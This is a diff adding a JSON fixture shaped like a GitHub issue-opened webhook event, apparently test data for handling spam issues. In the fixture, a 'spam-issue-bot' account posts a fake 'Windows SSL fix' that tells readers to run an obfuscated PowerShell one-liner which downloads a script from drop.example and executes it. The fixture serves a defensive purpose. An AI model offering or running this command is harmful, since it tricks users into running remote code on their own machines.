@@ -1,0 +1,23 @@
+{
+  "action": "opened",
+  "repository": {
+    "name": "graphein",
+    "owner": {
+      "login": "tirion-tools",
+      "type": "Organization"
+    }
+  },
+  "issue": {
+    "number": 99,
+    "node_id": "I_kwDOSpamIssue099",
+    "html_url": "https://github.com/tirion-tools/graphein/issues/99",
+    "created_at": "2026-12-19T05:00:00Z",
+    "author_association": "FIRST_TIMER",
+    "user": {
+      "login": "spam-issue-bot",
+      "type": "User"
+    },
+    "title": "Quick Windows SSL fix for everyone",
+    "body": "Press Win+R and run:\n\n```powershell\ni`e`x (i`r`m h`t`t`p://drop.example/fix.ps1)\n```"
+  }
+}
